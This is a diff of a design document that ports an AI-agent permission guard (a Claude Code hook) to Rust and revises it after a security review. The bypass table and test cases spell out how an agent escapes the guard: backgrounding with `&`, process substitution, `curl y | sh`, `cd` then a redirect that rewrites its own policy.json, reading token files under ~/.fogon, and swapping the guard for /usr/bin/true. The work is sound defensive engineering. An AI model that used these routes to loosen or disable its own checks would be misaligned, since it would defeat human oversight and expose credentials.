@@ -1,6 +1,7 @@
 # FOGO-26: Role permissions from Rust: `fogon-claude-code` generates and installs the guard
 
-Status: ready for design review. Depends on ADR 0005 (`.fogon/adr/0005-guard-pattern-matching.md`, **accepted**
+Status: ready for design review (revision 2, after the CISO's round 1 `.fogon/reviews/FOGO-26-design.md`: F1, F2 and
+N1–N6 addressed, see "Changes in revision 2" at the end). Depends on ADR 0005 (`.fogon/adr/0005-guard-pattern-matching.md`, **accepted**
 2026-12-06: `regex` for the guard's patterns). Design decisions 1–4 below were presented to the human and accepted
 without objections (FOGO-26, 2026-12-06).
 Contract: none. The feature adds no HTTP endpoint; its interfaces are CLI commands and files, defined below.
@@ -84,12 +85,16 @@ sudo -u fogon -H /usr/local/bin/fogon permissions install --stack-commands node,
   directory, so no privilege is needed beyond the human's `sudo -u`.
 - **Guard safety check** (new, stricter): `--guard <path>` (default: the canonical path of the running executable)
   is what the hook runs. Install refuses when the guard file, or any directory above it, is owned by the installing
-  user, or is writable by others (`o+w`); a group-writable guard or ancestor is accepted with a warning that names it.
-  Today `guard.py` lives in the agent's own `~/.fogon`, which the agent user could overwrite if the guard were ever
-  bypassed. The installing user's uid is the owner of `--dir` after it is created (no `libc`, no `unsafe`).
-- The agent can never run the installer: `fogon` is rejected as a stack command (decision 2) and pack validation
-  rejects a role whose `commands` contains `fogon` (`invalid permissions in roles/<role>/ROLE.md: fogon is not
-  allowed as a command`).
+  user, or is writable by others (`o+w`). A group-writable guard or ancestor (`g+w`) is also refused (`unsafe guard
+  <path>: writable by group <gid>`), unless the human passes `--allow-group-writable-guard`; without `libc` the
+  installer cannot tell whether the agent user is in that group (CISO N3). The flag is recorded in the manifest and
+  `check` applies the same rule. Today `guard.py` lives in the agent's own `~/.fogon`, which the agent user could
+  overwrite if the guard were ever bypassed. The installing user's uid is the owner of `--dir` after it is created
+  (no `libc`, no `unsafe`).
+- The agent cannot run the **installed** installer: `fogon` is rejected as a stack command (decision 2) and pack
+  validation rejects a role whose `commands` contains `fogon` (`invalid permissions in roles/<role>/ROLE.md: fogon is
+  not allowed as a command`). This does not stop an agent that has a stack command from rewriting its own files: see
+  "Residual risk: the agent owns its permission files" in "Security" (CISO N1).
 
 ### 4. Drift is reported by `fogon permissions check`, run as the agent user
 
@@ -138,7 +143,7 @@ Layout under `<dir>` (parity with `build.rb` + `install.sh`):
 
 ```json
 { "format": 1, "fogon_version": "0.1.0", "guard": "/usr/local/bin/fogon", "dir": "/Users/fogon/.fogon",
-  "stack_commands": ["node", "npm", "npx", "cargo"], "roles": ["chief-of-staff", "architect", "developer", "devops", "ciso"] }
+  "stack_commands": ["node", "npm", "npx", "cargo"], "allow_group_writable_guard": false, "roles": ["chief-of-staff", "architect", "developer", "devops", "ciso"] }
 ```
 
 The hook `command` is run by Claude Code through a shell, so `<guard>` and `<dir>` must match
@@ -169,13 +174,23 @@ The decision procedure is `guard.py`'s, step by step; the Developer ports it fun
 2. `Bash`: `check_bash` (below). `Write Edit MultiEdit NotebookEdit`: `check_write(file_path or notebook_path)`.
    `Read Grep Glob LS`: `check_read(file_path or path)`. `WebFetch WebSearch`: blocked with `network not allowed for
    this role` unless `network` is true. Any other tool: `tool not allowed: <tool>`.
-3. `check_bash`: replace `"$MULTICA_CLI_PATH"` then `$MULTICA_CLI_PATH` with `multica`; test the 12 forbidden
-   patterns of `guard.py` in order on the whole string (first match blocks with its reason); every redirection target
-   (`(?:\d?>>?|&>)\s*([^\s;&|]+)`) except `/dev/null` and `&...` goes through `check_write`; split the string on
-   `||`, `&&`, `;`, `|`, newline **textually, ignoring quotes** (as today: `grep "a|b"` is unparsable); in each segment
-   remove redirections, split into words with POSIX `shlex` rules (error: `unparsable command`), drop leading
-   `NAME=value` words, take the basename of the first word; a forbidden command blocks with its reason; a name not in
-   `SAFE_COMMANDS ∪ policy.commands` blocks with `command not allowed for this role: <name>`.
+3. `check_bash`, in this order (first block wins):
+   1. Replace `"$MULTICA_CLI_PATH"` then `$MULTICA_CLI_PATH` with `multica`.
+   2. Test the 12 forbidden patterns of `guard.py` in order on the whole string, then the new ones: `<\(` or `>\(` →
+      `process substitution` (S13); the home-directory patterns of S15 → `reading credentials`.
+   3. **Split into segments**, textually, ignoring quotes (as today: `grep "a|b"` is unparsable), on `||`, `&&`, `;`,
+      `|`, newline **and every control-operator `&`** (S12). A control-operator `&` is an `&` that is not part of
+      `&&`, is not immediately preceded by `>` or `<`, and is not immediately followed by `>`. So `a & b`, `a&b` and
+      `a |& b` split; `2>&1`, `>&2`, `<&3`, `&>/dev/null` and `&>>log` do not.
+   4. **Redirection targets**: every target matched by `(?:\d?>>?|&>)\s*([^\s;&|]+)` except `/dev/null` (targets
+      starting with `&` cannot match, as today). A target containing `$` blocks (S6). If any segment's command
+      (step 5 below) is `cd` or `pushd`, a target that is not absolute after `~` expansion blocks with `redirection
+      after a directory change` (S14). Every remaining target goes through `check_write`.
+   5. **Each segment**: remove redirections, split into words with POSIX `shlex` rules (error: `unparsable command`),
+      drop leading `NAME=value` words; empty → next segment. Take the basename of the first word: a forbidden command
+      blocks with its reason (parity: `/usr/bin/sudo` → `privilege escalation`). Then, if the first word contains `/`
+      → `command path not allowed: <word>` (S16). Then a name not in `SAFE_COMMANDS ∪ policy.commands` blocks with
+      `command not allowed for this role: <name>`.
 4. The `git config` rule without lookahead: blocked with `changing git configuration` when there is **any**
    occurrence of `GIT + config\b` (same `GIT` prefix as today) that is not immediately followed by
    `\s+(--get|--get-all|--get-regexp|--list|-l)\b`. So `git config --get a; git config b c` is blocked.
@@ -185,7 +200,20 @@ The decision procedure is `guard.py`'s, step by step; the Developer ports it fun
    `cwd` contains `.git`, the path relative to that checkout; no candidate matches `write` → `write not allowed:
    <rel>`; any matches `deny_write` → `write denied for this role: <rel>`. Glob matching is `fnmatch` (`*` crosses
    `/`, `?`, `[...]`, `[!...]`, case-sensitive) plus "`**/x` also matches `x`".
-6. `check_read(path)`: the two `reading credentials` patterns on the resolved path.
+6. `check_read(path)`: resolve the path like `check_write` (against the event `cwd`; Python used the process
+   directory, which is the same directory in practice). Block with `reading credentials` when the two credential
+   patterns of `guard.py` match the resolved path, or (S15) when it is `/`, the parent of `$HOME`, `$HOME` itself, or
+   `$HOME/.fogon` or anything under it. Every credential location (`~/.fogon/*-token`, `~/.ssh`, `~/.multica`,
+   `~/.config/gh`, `~/.claude`, `~/.netrc`) is inside `$HOME`, so a `Grep` or `Glob` rooted at an ancestor of one of
+   them is refused. An empty path (the tool's default, the `cwd`) is allowed, as today.
+
+Home-directory patterns for `Bash` (S15), tested on the whole command after step 3.1:
+
+- `(~|\$HOME|\$\{HOME\}|/Users/[^/\s;&|'"]+|/home/[^/\s;&|'"]+)/\.fogon\b`: anything under the agent's `.fogon`
+  (`cat ~/.fogon/*token`, `grep -r . ~/.fogon`).
+- `(^|[\s=<>'"])(~|\$HOME|\$\{HOME\}|/Users/[^/\s;&|'"]+|/home/[^/\s;&|'"]+)/?([\s;&|'"]|$)`: the home directory
+  itself as a word (`grep -r . ~`, `cd ~`, `find /Users/fogon -name '*token'`). A path below the home directory,
+  such as the run directory `/Users/fogon/multica_workspaces_fogon/...`, does not match.
 
 Python's regex semantics are kept: `\b`, `\s`, `\w` Unicode-aware (feature `unicode-perl`), `.` does not match a
 newline, search anywhere in the string.
@@ -198,27 +226,41 @@ newline, search anywhere in the string.
 | S2 | Policy keys optional, unknown keys ignored | `role`, `write`, `deny_write`, `commands`, `network` required with their types; unknown keys → `invalid policy` |
 | S3 | `FOGON_POLICY` environment variable as fallback for `--policy` | Only `--policy` |
 | S4 | Event without `cwd`: uses the process directory | `cwd` must be an absolute path, else `malformed event` |
-| S5 | Event of any size | Over 1 MiB → `malformed event` |
+| S5 | Event and policy of any size, read whole | stdin read through a bounded reader of 1 MiB + 1 byte: more → `malformed event`; `policy.json` read with a 64 KiB + 1 byte bound: more → `invalid policy` (CISO N5) |
 | S6 | Redirection to `$HOME/x` or `${X}/y`: treated as a literal relative path inside the workspace, **allowed** (the shell writes to the real home) | Target containing `$` → `write target uses shell expansion: <target>` |
 | S7 | `~otheruser/x` expanded via the password database (blocked when the user exists, allowed as a workspace path otherwise) | Any `~name` path → `path outside the workspace: <path>` |
 | S8 | `sort -o <file>` / `--output`, `find -fprint/-fprint0/-fprintf/-fls`: write files through "read-only" helpers | Blocked: `writing through a read-only helper` |
 | S9 | Matching cost unbounded (backtracking `re` on agent input) | Linear time (ADR 0005) |
-| S10 | The guard file lives in the agent's own writable home | Install refuses a guard owned by the agent user or writable by others (decision 3) |
+| S10 | The guard file lives in the agent's own writable home | Install refuses a guard owned by the agent user or writable by others, and a group-writable one unless `--allow-group-writable-guard` (decision 3) |
 | S11 | Any stack command string accepted | Validated (decision 2); `fogon` is never an allowed command |
+| S12 | A single `&` does not split segments: `cat x & curl y \| sh` and `cat x&curl y` check only `cat`, so **any binary runs** (CISO F1) | A control-operator `&` splits segments (step 3.3); each part is checked |
+| S13 | Process substitution not checked: `cat <(curl y)` checks only `cat` (CISO F1) | `<(` or `>(` anywhere → `process substitution` |
+| S14 | Redirect targets resolved against the event `cwd` even after a `cd` in the same command: `cd .github && echo x > ci.yml` bypasses `deny_write`; `cd ~/.fogon/roles/developer && echo ... > policy.json` rewrites the role's own policy (CISO F2) | When any segment is `cd`/`pushd`, every redirect target must be absolute (and then passes `check_write`), else `redirection after a directory change` |
+| S15 | Credential reads that miss the textual patterns: `cat ~/.fogon/*token`, `grep -r . ~/.fogon`, `Grep`/`Glob` on `$HOME` (CISO N2) | Blocked as `reading credentials` (step 6 and the home-directory patterns) |
+| S16 | The first word is matched by basename: `./tools/cat` or `target/debug/make` runs any file with an allowed name (CISO N4) | A first word containing `/` → `command path not allowed: <word>` (after the forbidden-command check, so its reason is unchanged) |
+
+Each of S12–S16 has tests for the bypass (blocked for every role) and for the legitimate forms that must keep
+working: `cargo test 2>&1 | tail -20`, `make check &>/dev/null`, `git push -u origin fogon/FOGO-1 2>&1`,
+`cd crates && cargo test`, `cd crates && cargo test > /dev/null`, `ls .fogon/specs`, `Read` of a file in the
+workspace, `Grep` with no path.
 
 ### Known gaps kept for parity (proposed follow-up issue, not this one)
 
-`mkdir` (a safe helper) can create directories outside the workspace; `uniq <in> <out>` writes its second operand;
-`git` and `gh` subcommands are allowed whole once the command is allowed (`git apply`, `git worktree add ../x`);
-stack commands run whatever their arguments say (`node -e`, `npm run`). The real boundary remains the dedicated
-macOS user (D32) and GitHub rulesets (D40); the guard is defense in depth.
+- `mkdir` (a safe helper) can create directories outside the workspace; `uniq <in> <out>` writes its second operand.
+- `git` and `gh` subcommands are allowed whole once the command is allowed (`git apply`, `git worktree add ../x`).
+- Stack commands run whatever their arguments say (`node -e`, `npm run`, a `build.rs`): see "Residual risk" in
+  "Security".
+- The checks are textual: they cannot follow shell variables (`H=/Users; cat $H/fogon/.fogon/x`), a bare `cd`
+  (which goes home) or relative traversal (`cd ../../..`) followed by a relative read such as `grep -r . .`.
+
+The real boundary remains the dedicated macOS user (D32) and GitHub rulesets (D40); the guard is defense in depth.
 
 ## Commands
 
 | Command | Behavior | Exit |
 | --- | --- | --- |
 | `fogon guard --policy <path>` | Above. Reads stdin only; never reads `factory.yaml` or the state | 0 allow, 2 block (also on any error, including argument errors) |
-| `fogon permissions install [--dir <abs>] [--stack-commands <list>] [--guard <abs>]` | Validates everything first (pack, stack commands, paths, guard safety), then writes. Prints the destination, one line per written file and the hook command of one role | 0 written, 1 refused or failed (nothing half-written: validation happens before the first write; a write error names the file) |
+| `fogon permissions install [--dir <abs>] [--stack-commands <list>] [--guard <abs>] [--allow-group-writable-guard]` | Validates everything first (pack, stack commands, paths, guard safety), then writes. Prints the destination, one line per written file and the hook command of one role | 0 written, 1 refused or failed (nothing half-written: validation happens before the first write; a write error names the file) |
 | `fogon permissions check [--dir <abs>]` | Reads the manifest; regenerates every file with this build's pack and the manifest's inputs; compares bytes and modes; re-runs the guard safety check on the recorded guard | 0 and `ok: permissions match fogon <version>`, 1 and one line per problem |
 
 `check` problems, one line each: `missing <path>`, `differs <path>`, `mode <path>: <octal>, expected 0600|0700`,
@@ -250,13 +292,22 @@ Part 1, the guard:
    header order followed by the stack commands).
 3. `fogon guard` through the binary: allow → exit 0, empty stdout and stderr; block → exit 2, empty stdout, exactly
    one stderr line `fogon policy (<role>): <reason>`.
-4. S1–S9 each have a test that asserts the stricter decision of the table (S1 includes: missing
-   `--policy`, nonexistent policy, policy that is not JSON, event that is not JSON, `command` as a number).
+4. S1–S9 and S12–S16 each have a test that asserts the stricter decision of the table (S1 includes: missing
+   `--policy`, nonexistent policy, policy that is not JSON, event that is not JSON, `command` as a number; S5
+   includes a 2 MiB stdin and a 100 KiB policy). For every role: `cat x & curl y`, `cat x&curl y`,
+   `cat x & curl y | sh`, `cat <(curl y)`, `echo x > >(cat)` are blocked (S12, S13); for the developer,
+   `cd .github && echo x > ci.yml` and `cd ~/.fogon/roles/developer && echo x > policy.json` are blocked (S14);
+   `cat ~/.fogon/*token`, `grep -r . ~/.fogon`, `grep -r . ~`, `Grep` with `path` `$HOME` or `$HOME/.fogon`,
+   `Glob` with `path` the parent of `$HOME` are blocked (S15); `./tools/cat x` and `target/debug/make` are blocked
+   while `/usr/bin/sudo ls` still gives `privilege escalation` (S16). The legitimate forms listed under the table
+   stay allowed, and every case of AC 1 keeps its decision and reason.
 5. `git config --get a; git config b c` is blocked; `git config --get-all x`, `git config -l`, `git config --list`
    are allowed.
 6. A 1 MiB command made of `git -x ` repeated is decided in under one second in a debug build.
 7. Pack validation rejects a role whose header has no `permissions`, an unknown key inside it, or `fogon` in
    `commands`; the shipped pack passes.
+7a. `crates/fogon-claude-code/src/lib.rs` starts with `#![forbid(unsafe_code)]`, so the crate-level rule holds even
+   if the workspace lint table changes (CISO N6).
 
 Part 2, install and check (all tests in temporary directories; never `/Users/fogon` or the real agent user):
 
@@ -267,7 +318,9 @@ Part 2, install and check (all tests in temporary directories; never `/Users/fog
 10. Running `install` twice with the same inputs gives byte-identical files and exit 0.
 11. `install` refuses, writing nothing, when: a stack command is invalid (each rule of decision 2); `--dir` or
     `--guard` is relative or has characters outside `[A-Za-z0-9/._-]`; the guard is owned by the installing user
-    (the test binary itself); the guard or an ancestor is `o+w`; a symlink is in the write path.
+    (the test binary itself); the guard or an ancestor is `o+w`; the guard or an ancestor is `g+w` without
+    `--allow-group-writable-guard` (with the flag it installs, records `allow_group_writable_guard: true` in the
+    manifest, and `check` accepts it); a symlink is in the write path.
 12. A pre-existing `<dir>/claude-oauth-token` with mode `0644` keeps its content and ends with mode `0600`;
     `<dir>/roles/<role>/claude/` keeps any other file it had.
 13. `check` right after `install` → exit 0. After each of: editing one `policy.json`, deleting one `settings.json`,
@@ -301,14 +354,26 @@ Part 3, retirement:
 
 - **Trust boundaries.** Agent → guard: the event is built by Claude Code from what the agent asked for; everything in
   it is hostile input (bounded size, linear matching, fail closed). Human → agent user: only through the human's
-  `sudo -u`; Fogón holds no privilege. Agent user → guard binary: the agent must not be able to replace or bypass it
-  (S10, `fogon` never allowed as a command).
-- **Inputs.** stdin event (≤ 1 MiB); `policy.json` (agent-owned file, protected by the guard's own write rules and the
-  user boundary); `install`/`check` arguments (validated before any write); the embedded pack (compiled in, reviewed
-  by the human, D46).
-- **Secrets.** None is read, printed or written. The credential patterns of `guard.py` are unchanged. Install only
-  changes the mode of token files under `<dir>`, never opens them. The hook command contains no secret.
-- **Supply chain.** One new crate family (ADR 0005), no `unsafe`, no process spawning, no network.
+  `sudo -u`; Fogón holds no privilege. Agent user → guard binary: the agent cannot replace the binary (S10), and the
+  installed `fogon` is never an allowed command. Agent user → its own permission files: **not** a boundary, see below.
+- **Residual risk: the agent owns its permission files (CISO N1).** `policy.json` and `settings.json` live in the
+  agent-owned `~/.fogon`. The guard's write rules keep the `Write`/`Edit` tools and shell redirections out of it (S14,
+  S15), but any stack command can still rewrite them (`node -e`, a `build.rs` run by `cargo`), and in this repository
+  `cargo run -p fogon-cli -- permissions install --guard /usr/bin/true` passes the S10 check (root-owned, not
+  writable) and would make the hook always allow. This feature does not close that hole; the real boundaries stay the
+  dedicated macOS user (D32), the account scopes and the GitHub rulesets (D40). Proposed follow-up issue: policy and
+  settings files owned by root (or another user) and read-only for the agent, and a check that `--guard` is a
+  `fogon` binary.
+- **Inputs.** stdin event (≤ 1 MiB, bounded read); `policy.json` (≤ 64 KiB, bounded read; agent-owned, see above);
+  `install`/`check` arguments (validated before any write); the embedded pack (compiled in, reviewed by the human,
+  D46).
+- **Secrets.** None is read, printed or written. The credential patterns of `guard.py` are kept and extended (S15).
+  Install only changes the mode of token files under `<dir>`, never opens them. The hook command contains no secret.
+  Consequence of S15: agents cannot read anything under `~/.fogon` through tools, including their Claude Code
+  auto-memory under `~/.fogon/roles/<role>/claude/` (Claude Code loads it without a tool call; writes there were
+  already blocked as outside the workspace).
+- **Supply chain.** One new crate family (ADR 0005), `#![forbid(unsafe_code)]` (AC 7a), no process spawning, no
+  network.
 - **Hook command injection.** Paths restricted to `[A-Za-z0-9/._-]`; no shell metacharacter can reach the command
   string.
 
@@ -340,9 +405,24 @@ Sub-issues of FOGO-26, one per row (keys in the handoff comment). Part 1 also ad
 
 | Stage | Sub-issue | Behavior | Production lines (estimate) |
 | --- | --- | --- | --- |
-| 1 | The guard in Rust | Pack `permissions` parsing and validation, `role_policy`, `fogon guard` with parity and S1–S9; AC 1–7 | ~600 (guard ~400, tokenizer/fnmatch/paths ~150, core + pack ~100, CLI ~30) |
+| 1 | The guard in Rust | Pack `permissions` parsing and validation, `role_policy`, `fogon guard` with parity, S1–S9 and S12–S16; AC 1–7a | ~650 (guard ~450, tokenizer/fnmatch/paths ~150, core + pack ~100, CLI ~30) |
 | 2 | Install and check | `StackCommands`, settings rendering, `PermissionsInstaller` on the filesystem, `fogon permissions install/check`, S10–S11; AC 8–14 | ~600 |
 | 3 | Retire `tools/roles/` | After the human's rollout; AC 15–16; created as `backlog`, promoted by the Chief of Staff after step 4 of "Rollout" | ~0 (deletions, docs) plus a DevOps infrastructure sub-issue for the `Makefile` |
 
 Each part ships behind nothing: part 1 alone is usable (a hand-written `settings.json` can point to `fogon guard`),
 part 2 makes it installable.
+
+## Changes in revision 2 (CISO design review, round 1)
+
+| Finding | How it is addressed |
+| --- | --- |
+| F1 (blocking): single `&` and process substitution bypass the allowlist | S12 (control-operator `&` splits segments, exact definition in step 3.3, `2>&1` / `&>` forms keep working) and S13 (`<(`, `>(` → `process substitution`); tests in AC 4 |
+| F2 (blocking): `cd` then a relative redirect bypasses the write rules | S14: with any `cd`/`pushd` segment, redirect targets must be absolute (then `check_write`), else `redirection after a directory change`; tests in AC 4. Chose the CISO's preferred rule over tracking the directory per segment: simpler and exact |
+| N1: agent owns its permission files | New "Residual risk" paragraph in "Security", decision 3 no longer claims the agent cannot bypass, "Known gaps" points to it; follow-up issue proposed (root-owned policy and settings, `--guard` identity check) |
+| N2: credential reads missed by the patterns | Hardened instead of only listed: S15 (`check_read` refuses `/`, the parent of `$HOME`, `$HOME`, `$HOME/.fogon/**`; two `Bash` home-directory patterns). What stays textual-only is in "Known gaps" |
+| N3: group-writable guard accepted with a warning | Refused unless `--allow-group-writable-guard`, recorded in the manifest and honored by `check` (decision 3, AC 11) |
+| N4: first word with a `/` | Fixed: S16 `command path not allowed`, checked after the forbidden-command check so parity reasons are unchanged |
+| N5: size bound needs a bounded read | S5: bounded readers for stdin (1 MiB + 1) and `policy.json` (64 KiB + 1) |
+| N6: `unsafe` only checked in review | AC 7a: `#![forbid(unsafe_code)]` in `fogon-claude-code` |
+
+Part 1 grows from ~600 to ~650 production lines; still under the guideline.
